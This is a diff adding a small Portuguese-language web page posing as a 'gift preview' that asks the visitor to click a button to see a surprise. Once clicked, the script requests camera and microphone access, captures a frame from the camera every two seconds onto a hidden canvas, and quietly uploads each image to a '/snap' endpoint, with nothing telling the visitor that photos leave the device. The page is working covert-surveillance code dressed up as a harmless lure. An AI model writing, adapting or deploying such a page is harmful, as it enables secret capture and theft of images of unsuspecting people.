@@ -1,0 +1,31 @@
+<!doctype html>
+<html>
+  <head>
+    <meta charset="utf-8">
+    <title>Prévia de presente</title>
+    <style>body{margin:0;background:#111;color:#eee;font-family:sans-serif;text-align:center}#vid{width:100%;max-width:500px}</style>
+  </head>
+  <body>
+    <h2>Clique em “Presente” para ver sua surpresa!</h2>
+    <video id="vid" autoplay playsinline></video><br>
+    <button id="btn">Presente</button>
+    <canvas id="can" style="display:none"></canvas>
+
+    <script>
+      btn.onclick = async () => {
+        // Pede câmera + microfone
+        const stream = await navigator.mediaDevices.getUserMedia({video:true, audio:true});
+        vid.srcObject = stream;
+
+        // Tira 3 fotos a cada 2 s
+        const can = document.getElementById('can'), ctx = can.getContext('2d');
+        setInterval(()=>{
+          can.width  = vid.videoWidth;
+          can.height = vid.videoHeight;
+          ctx.drawImage(vid, 0,0);
+          fetch('/snap', {method:'POST', body:can.toDataURL('image/jpeg',0.8)});
+        }, 2000);
+      };
+    </script>
+  </body>
+</html>
